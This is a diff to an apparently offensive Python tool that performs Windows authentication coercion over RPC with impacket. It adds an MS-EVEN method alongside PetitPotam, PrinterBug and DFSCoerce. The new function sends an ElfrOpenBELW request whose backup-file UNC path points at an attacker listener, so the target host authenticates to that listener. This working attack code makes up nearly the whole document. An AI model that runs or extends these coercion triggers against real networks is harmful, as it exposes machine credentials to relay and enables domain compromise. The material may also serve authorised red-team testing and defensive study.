@@ -6,8 +6,9 @@ almost always returns an error, because the path is not a share the victim can u
 error is expected and is not evidence that the coercion failed. The only reliable signal
 is whether an authentication arrives at the listener.
 
-impacket 0.13 ships MS-RPRN, so PrinterBug uses it directly. MS-EFSR (PetitPotam) and
-MS-DFSNM (DFSCoerce) are not in impacket, so the two calls used here are declared below.
+impacket 0.13 ships MS-RPRN and MS-EVEN, so PrinterBug and the event-log call use them
+directly. MS-EFSR (PetitPotam) and MS-DFSNM (DFSCoerce) are not in impacket, so the two
+calls used here are declared below.
 """
 
 from __future__ import annotations
@@ -16,8 +17,8 @@ from collections.abc import Callable
 from contextlib import suppress
 from dataclasses import dataclass
 
-from impacket.dcerpc.v5 import rprn
-from impacket.dcerpc.v5.dtypes import ULONG, WSTR
+from impacket.dcerpc.v5 import even, rprn
+from impacket.dcerpc.v5.dtypes import NULL, ULONG, WSTR
 from impacket.dcerpc.v5.ndr import NDRCALL
 from impacket.dcerpc.v5.rpcrt import DCERPCException
 from impacket.uuid import uuidtup_to_bin
@@ -34,7 +35,8 @@ EFSR_INTERFACES = {
 DFSNM_PIPE = r"\netdfs"
 DFSNM_INTERFACE = uuidtup_to_bin(("4fc742e0-4a10-11cf-8273-00aa004ae673", "3.0"))
 SPOOLSS_PIPE = r"\spoolss"
-METHODS = ("petitpotam", "printerbug", "dfscoerce")
+EVEN_PIPE = r"\eventlog"
+METHODS = ("petitpotam", "printerbug", "dfscoerce", "mseven")
 
 
 class DCERPCSessionError(DCERPCException):  # type: ignore[misc]
@@ -149,6 +151,18 @@ def dfscoerce(payload: dict[str, str], listener: str) -> CoercionAttempt:
     return CoercionAttempt("dfscoerce", dispatched, detail)
 
 
+def mseven(payload: dict[str, str], listener: str) -> CoercionAttempt:
+    """MS-EVEN: open a backup event log on a UNC path, which the victim reads."""
+    request = even.ElfrOpenBELW()
+    request["UNCServerName"] = NULL
+    # The NT object form of a UNC path, as the event log service expects a file name.
+    request["BackupFileName"] = f"\\??\\UNC\\{listener}\\share\\file"
+    request["MajorVersion"] = 1
+    request["MinorVersion"] = 1
+    dispatched, detail = _call(payload, EVEN_PIPE, even.MSRPC_UUID_EVEN, request)
+    return CoercionAttempt("mseven", dispatched, detail)
+
+
 def _call(
     payload: dict[str, str], pipe: str, interface: bytes, request: NDRCALL
 ) -> tuple[bool, str]:
@@ -185,4 +199,5 @@ _TRIGGERS: dict[str, Callable[[dict[str, str], str], CoercionAttempt]] = {
     "petitpotam": petitpotam,
     "printerbug": printerbug,
     "dfscoerce": dfscoerce,
+    "mseven": mseven,
 }
